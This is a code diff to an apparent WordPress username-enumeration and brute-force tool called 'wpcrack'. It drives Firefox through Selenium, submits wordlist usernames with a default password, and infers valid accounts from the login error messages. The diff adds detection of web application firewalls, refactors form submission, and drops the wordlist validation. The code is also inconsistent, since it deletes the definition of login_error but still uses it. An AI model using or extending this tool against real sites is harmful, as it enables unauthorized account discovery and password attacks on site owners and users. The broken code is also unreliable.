@@ -24,13 +24,16 @@ from wpcrack.core.core import (
         divide_line,
         get_mode,
         log_info,
-        recording_user
+        recording_user,
+        check_waf,
+        send_form
         )
 from wpcrack.core.driver_firefox import driver_firefox
 from wpcrack.triggers import (
         trigger_user_unknown, 
         trigger_user_known,
-        trigger_incorrect_password
+        trigger_incorrect_password,
+        trigger_waf
         )
 from selenium.webdriver.common.by import By
 
@@ -41,25 +44,12 @@ def brute_users(data:dict[str]):
     
     log_info(info=f"start wpcrack: {url}")
     
-    form_fields = get_form_fields()
-    login_field = form_fields["login"]
-    password_field = form_fields["password"]
-    submit_button = form_fields["submit"]
-    login_error = form_fields["login_error"]
     default_password = "password"
 
     headless_mode = get_mode()
     driver = None
 
     users_list = get_wordlist(wordlist_file=users_file)
-    if users_list == None:
-        text_file_not_found = f"file not found {users_file}"
-        sys.exit(f"| {RED}file not found: {BOLD}{users_file}{RESET}")
-        log_info(info=text_file_not_found)
-    if len(users_list) == 0:
-        text_file_empty = f"file empty: {users_file}"
-        sys.exit(f"| {RED}file empty: {BOLD}{users_file}{RESET}")
-        log_info(info=text_file_empty)
 
     print(
             f"| {BOLD}url:              {GREEN}{url}{RESET}\n"
@@ -78,6 +68,9 @@ def brute_users(data:dict[str]):
         driver = driver_firefox()
         driver.get(url)
         time.sleep(3)
+
+        page_source = driver.page_source
+        check_waf(page_source=page_source)
         
         for count_user, user in enumerate(users_list, start=1):
             print(
@@ -85,20 +78,14 @@ def brute_users(data:dict[str]):
                     f"{GREEN}check username: {user}{RESET}"
                     )
             
-            login_input = driver.find_element(By.NAME, login_field)
-            password_input = driver.find_element(By.NAME, password_field)
-            submit_input = driver.find_element(By.NAME, submit_button)
-            
-            login_input.send_keys(user)
-            password_input.send_keys(default_password)
-            submit_input.click()
+            send_form(driver, user=user, password=default_password)
 
             try:
                 error = driver.find_element(By.ID, login_error).text
             except Exception as err:
                 page_source = driver.page_source
                 if user not in page_source:
-                    sys.exit(f"{RED}unknown error...{RESET}")
+                    sys.exit(f"| {RED}unknown error...{RESET}")
                 else:
                     recording_user(file_name=result_file_name, user=user)
                     continue
@@ -127,9 +114,6 @@ def brute_users(data:dict[str]):
                         )
                 recording_user(file_name=result_file_name, user=user)
     
-        if driver:
-            driver.quit()
-
     except KeyboardInterrupt:
         sys.exit(f"\n{RED}Exit...{RESET}")
     except Exception as err:
@@ -137,4 +121,10 @@ def brute_users(data:dict[str]):
             driver.quit()
         log_info(info=err)
         sys.exit(f"| {RED}Error: {BOLD}{err}{RESET}")
+
+    finally:
+        if driver:
+            driver.quit()
+
+
 
